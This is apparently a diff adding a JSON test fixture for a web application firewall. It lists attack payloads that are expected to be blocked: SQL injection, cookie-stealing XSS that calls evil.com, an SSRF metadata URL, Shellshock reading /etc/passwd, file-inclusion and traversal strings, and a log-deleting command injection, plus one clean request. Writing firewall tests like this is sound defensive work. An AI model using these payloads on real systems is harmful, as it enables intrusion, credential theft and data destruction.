@@ -1,0 +1,10 @@
+[
+  {"key": "sqli", "label": "SQL Injection", "expect": "blocked", "payload": "SELECT * FROM users WHERE username = 'admin' AND password = 'or 1=1 --'"},
+  {"key": "xss", "label": "Cross-Site Scripting", "expect": "blocked", "payload": "<script>fetch('https://evil.com/steal?cookie=' + document.cookie)</script>"},
+  {"key": "ssrf", "label": "SSRF / Metadata", "expect": "blocked", "payload": "http://169.254.169.254/latest/meta-data/local-hostname"},
+  {"key": "rce", "label": "Shellshock RCE", "expect": "blocked", "payload": "() { :;}; echo `/bin/cat /etc/passwd`"},
+  {"key": "lfi", "label": "Local File Inclusion", "expect": "blocked", "payload": "../../../../etc/passwd%00"},
+  {"key": "path", "label": "Path Traversal", "expect": "blocked", "payload": "../../windows/system32/cmd.exe"},
+  {"key": "cmd", "label": "Command Injection", "expect": "blocked", "payload": "admin; rm -rf /var/log/* &"},
+  {"key": "clean", "label": "Clean Request", "expect": "allowed", "payload": "Search for enterprise cloud security best practices and WAF guidelines."}
+]
